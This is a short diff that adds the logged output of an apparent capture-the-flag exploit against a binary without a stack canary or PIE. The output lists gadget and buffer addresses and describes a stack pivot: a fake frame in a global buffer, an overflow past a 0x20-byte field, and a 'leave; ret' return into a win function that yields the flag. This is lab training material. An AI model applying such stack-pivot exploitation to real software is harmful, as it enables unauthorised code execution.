@@ -1,0 +1,7 @@
+    protections: arch=amd64 RELRO=Partial canary=False NX=True PIE=False
+    profile (global): 0x404080
+    leave; ret: 0x401366
+[*] profile at fake: [new rbp][ret][win]  (leave: rsp = rbp; pop rbp; then ret pops our chain)
+[*] Bio overflow: 0x20 bytes + saved rbp = fake + return = leave; ret
+    output: b'FLAG{leave_ret_moves_the_stack}\n\n'
+[+] FLAG: FLAG{leave_ret_moves_the_stack}
